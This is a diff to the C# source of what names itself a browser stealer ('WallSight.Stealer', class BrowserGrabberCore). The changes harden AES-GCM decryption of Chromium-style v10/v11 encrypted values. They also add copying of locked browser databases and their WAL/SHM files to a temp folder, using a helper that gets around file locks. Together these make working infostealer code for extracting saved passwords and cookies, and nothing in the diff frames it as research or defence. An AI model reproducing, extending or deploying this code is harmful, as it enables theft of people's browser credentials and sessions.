@@ -2,6 +2,7 @@ using System.Security.Cryptography;
 using System.Text;
 using System.Text.Json;
 using Microsoft.Win32;
+using WallSight.Stealer.WinAPI;
 
 namespace WallSight.Stealer.Core.Browsers;
 
@@ -79,60 +80,110 @@ public static class BrowserGrabberCore
         return key.GetValue("")?.ToString() ?? string.Empty;
     }
 
-    public static string DecryptValue(byte[] encrypted, byte[] key)
+    public static byte[]? DecryptValueBytes(byte[] encrypted, byte[] key)
     {
         if (encrypted == null || encrypted.Length < 28)
-            throw new InvalidDataException(
-                "[DecryptValue ERROR] Encrypted data equal null, or smaller than 28 bytes"
-            );
+            return null;
 
-        int offset = 0;
-        if (
-            encrypted[0] == 0x76 // V
-            && encrypted[1] == 0x31 // 1
-            && (
-                encrypted[2] == 0x30 // 0
-                || encrypted[2] == 0x31 // 1
+        try
+        {
+            int offset = 0;
+            if (
+                encrypted.Length >= 3
+                && encrypted[0] == 0x76
+                && encrypted[1] == 0x31
+                && (encrypted[2] == 0x30 || encrypted[2] == 0x31)
             )
-        )
-            offset = 3;
+                offset = 3;
 
-        int nonceLen = 12;
-        int authTagLen = 16;
+            const int nonceLen = 12;
+            const int tagLen = 16;
 
-        if (encrypted.Length <= offset + nonceLen + authTagLen)
-            throw new InvalidDataException(
-                "[DecryptValue ERROR] Have no cipher text in encrypted value"
-            );
+            if (encrypted.Length < offset + nonceLen + tagLen)
+                return null;
 
-        byte[] nonce = new byte[nonceLen];
-        Array.Copy(encrypted, offset, nonce, 0, nonceLen);
-        byte[] authTag = new byte[authTagLen];
-        Array.Copy(encrypted, encrypted.Length - authTagLen, authTag, 0, authTagLen);
+            byte[] nonce = new byte[nonceLen];
+            Array.Copy(encrypted, offset, nonce, 0, nonceLen);
 
-        int cipherLen = encrypted.Length - offset - nonceLen - authTagLen;
-        byte[] cipher = new byte[cipherLen];
-        Array.Copy(encrypted, offset + nonceLen, cipher, 0, cipherLen);
+            byte[] tag = new byte[tagLen];
+            Array.Copy(encrypted, encrypted.Length - tagLen, tag, 0, tagLen);
 
-        byte[] plain = new byte[cipherLen];
+            int cipherLen = encrypted.Length - offset - nonceLen - tagLen;
+            if (cipherLen <= 0)
+                return null;
 
-        using var aes = new AesGcm(key, authTagLen);
-        aes.Decrypt(nonce, cipher, authTag, plain);
-        return Encoding.UTF8.GetString(plain);
+            byte[] cipher = new byte[cipherLen];
+            Array.Copy(encrypted, offset + nonceLen, cipher, 0, cipherLen);
+
+            byte[] plain = new byte[cipherLen];
+            using var aes = new AesGcm(key, tagLen);
+            aes.Decrypt(nonce, cipher, tag, plain);
+            return plain;
+        }
+        catch
+        {
+            return null;
+        }
+    }
+
+    public static string? DecryptValue(byte[] encrypted, byte[] key)
+    {
+        var bytes = DecryptValueBytes(encrypted, key);
+        return bytes == null ? null : Encoding.UTF8.GetString(bytes);
     }
 
     public static string CopyDatabaseToTemp(string dbPath, string suffix = "")
     {
         string tempDb = Path.Combine(Path.GetTempPath(), $"{Guid.NewGuid():N}_{suffix}");
-        using var src = File.Open(
-            dbPath,
-            FileMode.Open,
-            FileAccess.Read,
-            FileShare.ReadWrite | FileShare.Delete
-        );
-        using var dst = File.Create(tempDb);
-        src.CopyTo(dst);
+
+        try
+        {
+            using var src = File.Open(
+                dbPath,
+                FileMode.Open,
+                FileAccess.Read,
+                FileShare.ReadWrite | FileShare.Delete
+            );
+            using var dst = File.Create(tempDb);
+            src.CopyTo(dst);
+        }
+        catch (IOException)
+        {
+            if (!HandleHelper.CopyLockedFile(dbPath, tempDb))
+                throw new IOException($"Failed to copy locked file: {dbPath}");
+        }
+
+        // Копируем WAL и SHM, если есть
+        CopySidecarIfExists(dbPath + "-wal", tempDb + "-wal");
+        CopySidecarIfExists(dbPath + "-shm", tempDb + "-shm");
+
         return tempDb;
+    }
+
+    private static void CopySidecarIfExists(string src, string dst)
+    {
+        if (!File.Exists(src))
+            return;
+
+        try
+        {
+            using var s = File.Open(
+                src,
+                FileMode.Open,
+                FileAccess.Read,
+                FileShare.ReadWrite | FileShare.Delete
+            );
+            using var d = File.Create(dst);
+            s.CopyTo(d);
+        }
+        catch (IOException)
+        {
+            try
+            {
+                HandleHelper.CopyLockedFile(src, dst);
+            }
+            catch { }
+        }
     }
 
     public static int IndexOf(byte[] source, byte[] pattern)
